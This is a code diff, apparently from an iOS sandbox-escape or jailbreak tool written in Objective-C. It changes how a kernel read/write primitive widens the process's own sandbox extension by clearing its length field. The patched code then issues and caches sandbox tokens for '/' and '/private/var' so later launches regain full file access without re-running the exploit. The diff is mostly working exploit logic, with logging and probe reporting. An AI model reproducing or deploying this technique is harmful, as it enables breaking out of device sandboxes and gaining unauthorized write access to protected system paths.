@@ -184,10 +184,10 @@ static BOOL VSSandboxAllowsProtectedWrites(void) {
 }
 
 static BOOL VSConsumeTokens(NSDictionary<NSString *, NSString *> *tokens) {
-    // After the own-extension in-place patch the sandbox is already open for
-    // "/"; do not consume a cached token that a later launch may still need.
+    // When the own extension was widened in place the sandbox already covers
+    // every path; keep the cached tokens for a later launch.
     if (VSSandboxAllowsProtectedWrites()) {
-        VSNote(@"Sandbox is already dropped for this process; token consumption skipped.");
+        VSNote(@"Sandbox extension already covers every path; token consumption skipped.");
         return YES;
     }
     if (![tokens isKindOfClass:NSDictionary.class] || !tokens.count) return NO;
@@ -442,12 +442,15 @@ static int VSSandboxEscapeLocked(void) {
         }
 
         NSString *failure = nil;
-        // Patch this process's real read-write extension in place to "/"
-        // (data buffer + length only; no cred/label/list writes). The handle
-        // stays active for the rest of the process. A "/" token is requested
-        // only so a later launch can restore access without the exploit.
+        // Widen this process's real read-write extension in place by clearing
+        // only its length with the zero carrier (no cred/label/list writes
+        // and no unsigned-max write on the small heap record), issue "/" and
+        // "/private/var" tokens while it is active, and release the widened
+        // record. VSConsumeTokens() below consumes the tokens in this process
+        // and they are cached per boot for later launches; if no token can be
+        // issued, the widened own handle stays active as a fallback.
         NSDictionary<NSString *, NSString *> *tokens = krw_sandbox_issue_tokens(
-            @[@"/"], logger, &failure);
+            @[@"/", @"/private/var"], logger, &failure);
         int closed = krw_deinit();
         VSNote([NSString stringWithFormat:@"krw_deinit=%d", closed]);
         VSRemoveStateFile(kAttemptsFile);
@@ -474,11 +477,11 @@ static int VSSandboxEscapeLocked(void) {
         VSNote([NSString stringWithFormat:@"Sandbox probes: %@", probe]);
         if (escaped) {
             VSRecordStatus([NSString stringWithFormat:
-                @"OK: process extension opened for /; protected write probes: %@",
+                @"OK: own extension widened to all paths; protected write probes: %@",
                 probe]);
         } else {
             VSRecordStatus([NSString stringWithFormat:
-                @"Sandbox extension opened but probes failed (tokens=%lu): %@",
+                @"Sandbox extension widened but probes failed (tokens=%lu): %@",
                 (unsigned long)tokens.count, probe]);
         }
         return escaped ? 0 : -3;
